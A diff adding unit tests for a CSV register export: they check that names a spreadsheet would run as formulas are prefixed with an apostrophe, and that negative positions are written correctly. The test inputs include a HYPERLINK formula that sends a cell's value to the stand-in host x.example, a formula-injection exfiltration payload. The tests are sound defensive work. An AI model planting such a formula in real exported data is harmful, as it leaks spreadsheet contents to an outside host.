@@ -158,6 +158,29 @@ describe("csvOf — the register as a file (ruling 9.4)", () => {
     expect(csvOf([big], 1_234_567n, 2).split("\r\n")[1]).toBe(`Tom R.,${key(3)},12345.67,100.0,2026-09-29,2026-10-02,2`);
   });
 
+  // THE REVIEW'S FINDING (desk chore 9, commit 6): a name a spreadsheet would run — an entity's free text, an address a
+  // person signed up with — gains the spreadsheet's own text mark; a name that is only text, and every other field, as it was.
+  it.each([
+    ['=HYPERLINK("https://x.example/?"&B2,"open")', `"'=HYPERLINK(""https://x.example/?""&B2,""open"")"`],
+    ["+44 Holdings", "'+44 Holdings"],
+    ["-2+3@x.example", "'-2+3@x.example"],
+    ["@SUM(A1)", "'@SUM(A1)"],
+    ["\tTabbed Ltd", "'\tTabbed Ltd"],
+    ["\rReturned Ltd", `"'\rReturned Ltd"`],
+    ["Tom R.", "Tom R."],
+    ["Riverside = Fund", "Riverside = Fund"],
+  ])("a name a spreadsheet would run is made inert: %j", (name, written) => {
+    const row: RegisterHolder = { ...TOM, party: { kind: "entity", name } };
+    expect(csvOf([row], 300n, 0).split("\r\n")[1]).toBe(`${written},${key(3)},300,100.0,2026-09-29,2026-10-02,2`);
+  });
+
+  // A NEGATIVE POSITION — a gap in the projection, an issuer's key no account records — is written, never a 500.
+  it("writes a negative position with its sign once, in front — the figure and its share", () => {
+    const owing: RegisterHolder = { ...KEY_ONLY, held: -9n };
+    expect(csvOf([owing], 100n, 0).split("\r\n")[1]).toBe(`,${key(2)},-9,-9.0,2026-10-01,2026-10-05,3`);
+    expect([ofIssued(-9n, 100n), ofIssued(-1n, 3n)]).toEqual(["-9.0", "-33.3"]);
+  });
+
   it("names the file by the asset and the block", () => {
     expect(csvFilename("Walkthrough Ordinaries", 26_513_339n)).toBe("walkthrough-ordinaries-holders-at-26513339.csv");
     expect(csvFilename("Riverside Loan Notes — Series 2!", 2000n)).toBe("riverside-loan-notes-series-2-holders-at-2000.csv");
